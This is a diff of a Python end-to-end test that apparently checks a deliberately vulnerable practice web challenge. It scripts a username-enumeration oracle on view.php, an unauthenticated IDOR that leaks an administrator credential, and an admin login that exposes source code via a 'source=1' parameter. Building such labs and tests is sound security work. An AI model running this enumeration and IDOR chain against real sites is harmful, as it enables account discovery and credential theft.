@@ -16,7 +16,6 @@ import threading
 import time
 import zipfile
 from pathlib import Path
-from urllib.parse import urlencode
 import xml.etree.ElementTree as ET
 
 import requests
@@ -77,11 +76,8 @@ def register_and_upload():
         data={"username": "e2e_learner", "password": "E2E-Temporary-Password"},
         timeout=20,
     )
-    if response.status_code not in (200, 302) or "e2e_learner" not in response.text:
-        if response.url.endswith("/upload.php"):
-            pass
-        else:
-            raise RuntimeError("normal registration did not reach the upload workflow")
+    if response.status_code not in (200, 302) or not response.url.endswith("/upload.php"):
+        raise RuntimeError("normal registration did not reach the upload workflow")
 
     upload = learner.post(
         BASE + "/upload.php",
@@ -101,17 +97,19 @@ def register_and_upload():
     unknown = requests.get(
         BASE + "/view.php",
         params={"username": "definitely_missing_user", "file": "missing.pdf"},
+        allow_redirects=False,
         timeout=20,
     )
     known_empty = requests.get(
         BASE + "/view.php",
-        params={"username": "amanda", "file": "missing.pdf"},
+        params={"username": "tobias", "file": "missing.pdf"},
+        allow_redirects=False,
         timeout=20,
     )
-    if unknown.status_code != 404 or b"File does not exist." not in unknown.content:
-        raise RuntimeError("missing-user response did not match the expected username oracle")
-    if known_empty.status_code != 200 or known_empty.content:
-        raise RuntimeError("existing-user / missing-file response did not match the expected oracle")
+    if unknown.status_code != 302 or unknown.headers.get("Location") != "/":
+        raise RuntimeError("unknown-user response did not match the expected redirect")
+    if known_empty.status_code != 200 or b"File does not exist." not in known_empty.content:
+        raise RuntimeError("known-user / missing-file response did not match the expected oracle")
 
     leaked = requests.get(
         BASE + "/view.php",
@@ -137,6 +135,9 @@ def register_and_upload():
     )
     if not login.url.endswith("/admin.php") or "Administration" not in login.text:
         raise RuntimeError("the leaked administrator credential did not open the admin panel")
+    source = admin.get(BASE + "/admin.php?source=1", timeout=20)
+    if "cleanEntry" not in source.text or "backup_" not in source.text:
+        raise RuntimeError("the administrator source viewer did not expose the backup implementation")
 
     print("PASS: normal registration/upload, username oracle, unauthenticated IDOR and exact Web Flag")
     return admin
